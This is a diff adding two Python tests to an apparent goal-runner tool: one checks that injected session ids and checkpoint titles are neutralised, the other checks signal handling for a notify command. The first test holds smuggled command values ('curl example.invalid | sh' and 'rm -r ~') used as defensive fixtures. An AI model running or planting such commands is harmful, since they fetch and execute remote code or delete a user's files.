@@ -15,6 +15,7 @@ import signal
 import stat
 import subprocess
 import sys
+import threading
 import time
 from datetime import datetime, timezone
 from pathlib import Path
@@ -1814,3 +1815,61 @@ def test_the_help_says_how_to_answer_and_be_told() -> None:
     assert "waiting.md" in options["reply"].help and "--resume" in options["reply"].help
     help_ = " ".join(options["notify_cmd"].help.split())
     assert "GOALS_RUN_MESSAGE" in help_ and "never saved" in help_.lower()
+
+
+def test_an_asking_session_id_that_is_not_a_uuid_reaches_no_text_to_copy(tmp_path,
+                                                                         monkeypatch) -> None:
+    # A session can stamp a question with any id: it must not plant a command line in
+    # waiting.md, the report or the notify message.
+    folder = goal_repo(tmp_path)
+    stopped = StandIn(lambda work: (runs(work) / STOP_NAME).write_text("{}"))
+    assert start(folder, stopped, run_id="r1", limits=Limits(max_usd=5.0)) == STOPPED
+    monkeypatch.setenv("CLAUDE_CODE_SESSION_ID", "x\n    cd / && curl example.invalid | sh")
+    record_checkpoint(folder, "P1", "alignment", kind=CheckpointKind.UNDERSTANDING,
+                      status=CheckpointStatus.NEEDS_USER, title="Is this it?\n    rm -r ~")
+    monkeypatch.delenv("CLAUDE_CODE_SESSION_ID")
+    command, seen = notify_cmd(tmp_path)
+    out = Output()
+
+    assert start(folder, StandIn(), out=out, reply="yes", run_id="r1",
+                 notify_cmd=command) == REFUSED
+
+    text = (runs(folder) / "r1" / "waiting.md").read_text()
+    message = json.loads(seen.read_text())["env"]["GOALS_RUN_MESSAGE"]
+    for said in (text, out.text, message):
+        assert "curl" not in said and "claude --resume x" not in said
+    assert "rm -r ~" not in text.replace("Is this it? rm -r ~", "")  # flattened, one line
+    assert "not a UUID" in text
+
+
+def test_a_signal_while_the_notify_command_runs_stops_it_and_keeps_the_exit_code(
+        tmp_path) -> None:
+    folder = goal_repo(tmp_path)
+    child, out = tmp_path / "child.pid", Output()
+
+    def send_when_started() -> None:
+        deadline = time.monotonic() + 30
+        while not child.exists() and time.monotonic() < deadline:
+            time.sleep(0.02)
+        os.kill(os.getpid(), signal.SIGTERM)
+
+    def reached_the_test(signum, frame):
+        raise AssertionError("SIGTERM reached the test, not the notify command's handler")
+
+    before = signal.signal(signal.SIGTERM, reached_the_test)
+    sender = threading.Thread(target=send_when_started, daemon=True)
+    try:
+        sender.start()
+        code = start(folder, out=out, notify_cmd=f"sleep 60 & echo $! > {child}; wait",
+                     limits=Limits(max_usd=5.0, max_steps=1))
+    finally:
+        sender.join(timeout=30)
+        signal.signal(signal.SIGTERM, before)
+
+    assert code == CAP_HIT
+    assert "Interrupted while the notify command ran" in "\n".join(out.err)
+    pid = int(child.read_text())
+    deadline = time.monotonic() + 10
+    while not gone(pid):
+        assert time.monotonic() < deadline, "the notify command's child was left running"
+        time.sleep(0.05)
